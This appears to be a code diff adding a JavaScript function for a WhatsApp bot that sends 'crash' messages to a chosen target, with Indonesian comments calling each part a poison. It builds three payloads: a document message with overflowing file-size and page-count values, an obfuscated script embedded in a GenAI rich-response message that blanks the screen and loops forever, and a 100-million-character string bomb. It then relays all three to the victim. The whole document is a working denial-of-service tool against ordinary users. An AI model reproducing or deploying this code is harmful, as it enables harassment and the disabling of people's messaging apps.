@@ -1,0 +1,121 @@
+async function blankFreezeHard(sock, target, customText) {
+  try {
+    const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+    // ============================================================
+    // RACUN 1: Native Integer Overflow (File Size Raksasa)
+    // 34 digit angka maksa parser C++/Java nge-crash (Fatal Exception).
+    // ============================================================
+    const overflowBomb = {
+      groupStatusMessageV2: {
+        message: {
+          interactiveMessage: {
+            header: {
+              documentMessage: {
+                url: "https://mmg.whatsapp.net/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc",
+                mimetype: "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+                fileSha256: "ld5gnmaib+1mBCWrcNmekjB4fHhyjAPOHJ+UMD3uy4k=",
+                // Angka 34 digit: Melebihi batas Long (64-bit) & UInt
+                fileLength: "9999999999999999999999999999999999",
+                pageCount: 999999999999999999,
+                mediaKey: "5c/W3BCWjPMFAUUxTSYtYPLWZGWuBV13mWOgQwNdFcg=",
+                fileName: "CRASH_OVERFLOW.pptx",
+                fileEncSha256: "pznYBS1N6gr9RZ66Fx7L3AyLIU2RY5LHCKhxXerJnwQ=",
+                directPath: "/v/t62.7119-24/30578306",
+                mediaKeyTimestamp: "1715880173",
+                contactVcard: true
+              },
+              title: " ",
+              hasMediaAttachment: true
+            },
+            body: { text: " " },
+            nativeFlowMessage: {}
+          }
+        }
+      }
+    };
+
+    // ============================================================
+    // RACUN 2: WebView Blackout Persistence
+    // ============================================================
+    const tagBuka  = String.fromCharCode(60) + 'script' + String.fromCharCode(62);
+    const tagTutup = String.fromCharCode(60) + '/script' + String.fromCharCode(62);
+    const jsCrash = [
+      tagBuka,
+      '(function(){',
+      'try{',
+      '  document.body.innerHTML = "<div style=\\"position:fixed;inset:0;background:#000;z-index:999999\\"></div>";',
+      '  while(true){}',
+      '}catch(e){}',
+      '})();',
+      tagTutup
+    ].join('');
+
+    const persistentBlackout = {
+      groupStatusMessageV2: {
+        message: {
+          richResponseMessage: {
+            messageType: 1,
+            unifiedResponse: {
+              data: Buffer.from(JSON.stringify({
+                __typename: "GenAIUnifiedResponse",
+                response_id: "persist_" + Date.now().toString(36),
+                sections: [{
+                  __typename: "GenAIUnifiedResponseSection",
+                  view_model: {
+                    __typename: "GenAISingleLayoutViewModel",
+                    primitive: {
+                      __typename: "FOAHtmlPrimitiveDemoDONOTUSE",
+                      trusted_sources: [],
+                      payload: jsCrash
+                    }
+                  }
+                }]
+              })).toString("base64")
+            }
+          }
+        }
+      }
+    };
+
+    // ============================================================
+    // RACUN 3: Massive String Bomb (100 Juta Karakter)
+    // Peringatan: Ini makan RAM gede di sisi sender (server lu)
+    // ============================================================
+    const MEGA_STRING = "\u3164".repeat(100000000); // 100 juta char
+    const burier = {
+      extendedTextMessage: {
+        text: MEGA_STRING,
+        contextInfo: { isForwarded: true, forwardingScore: 999 }
+      }
+    };
+
+    // ============================================================
+    // EXECUTION
+    // ============================================================
+    
+    // 1. Tembak Overflow Bomb (Target Crash Native)
+    try {
+      const m1 = generateWAMessageFromContent(target, overflowBomb, {});
+      await sock.relayMessage(target, m1.message, { messageId: m1.key.id, noSelfSync: true });
+      await sleep(200);
+    } catch(e) { console.error('Overflow fail:', e.message); }
+
+    // 2. Tembak Persistent Blackout
+    try {
+      const m2 = generateWAMessageFromContent(target, persistentBlackout, {});
+      await sock.relayMessage(target, m2.message, { messageId: m2.key.id, noSelfSync: true });
+      await sleep(200);
+    } catch(e) { console.error('Blackout fail:', e.message); }
+
+    // 3. Tembak 100 Juta Karakter
+    try {
+      console.log('[BLANK] Generating 100M string payload...');
+      const m3 = generateWAMessageFromContent(target, burier, {});
+      await sock.relayMessage(target, m3.message, { messageId: m3.key.id, noSelfSync: true });
+    } catch(e) { console.error('Mega String fail:', e.message); }
+
+  } catch (e) {
+    console.error('[BLANK-HARD]', e.message);
+  }
+}
